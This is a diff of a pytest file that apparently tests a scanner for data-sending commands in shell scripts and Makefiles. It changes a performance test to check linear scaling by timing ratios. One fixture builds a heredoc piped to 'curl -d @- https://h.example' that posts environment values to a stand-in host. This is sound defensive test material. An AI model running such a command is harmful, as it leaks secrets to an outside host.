@@ -92,12 +92,26 @@ def test_F4_a_send_next_to_a_quiet_stage_is_still_a_send():
 
 # --- F2 -------------------------------------------------------------------------------------------------------------------------
 
-@pytest.mark.parametrize("files", [
-    {"scripts/x.sh": "#!/bin/bash\necho " + (D + "(b) \\\n") * 4000 + "\n"},
-    {"Makefile": "all:\n\techo " + (D + D + "(b) \\\n") * 4000 + "\n"},
-    {"scripts/x.sh": "cat <<EOF | curl -d @- https://h.example\n" + (D + "(env)\n") * 1000 + "EOF\n"},
-])
-def test_F2_one_statement_with_many_commands_or_many_sending_lines_is_read_in_linear_time(files):
-    started = time.perf_counter()
-    findings(files)
-    assert time.perf_counter() - started < 2.0
+SHAPES = {
+    "many commands in one statement": lambda n: {"scripts/x.sh": "#!/bin/bash\necho " + (D + "(b) \\\n") * n + "\n"},
+    "many commands in one recipe": lambda n: {"Makefile": "all:\n\techo " + (D + D + "(b) \\\n") * n + "\n"},
+    "many sending lines of one heredoc": lambda n: {
+        "scripts/x.sh": "cat <<EOF | curl -d @- https://h.example\n" + (D + "(env)\n") * n + "EOF\n"},
+}
+
+
+def _best(files: dict[str, str]) -> float:
+    times = []
+    for _ in range(3):
+        started = time.perf_counter()
+        findings(files)
+        times.append(time.perf_counter() - started)
+    return min(times)
+
+
+@pytest.mark.parametrize("shape", sorted(SHAPES))
+def test_F2_one_statement_with_many_commands_or_many_sending_lines_is_read_in_linear_time(shape):
+    """Eight times the lines takes about eight times as long (quadratic was 64 times); best of three, a ratio, so a slow
+    runner does not fail it."""
+    small, big = _best(SHAPES[shape](250)), _best(SHAPES[shape](2000))
+    assert big / max(small, 1e-3) < 24, f"{shape}: x{big / max(small, 1e-3):.1f} for 8x the lines"
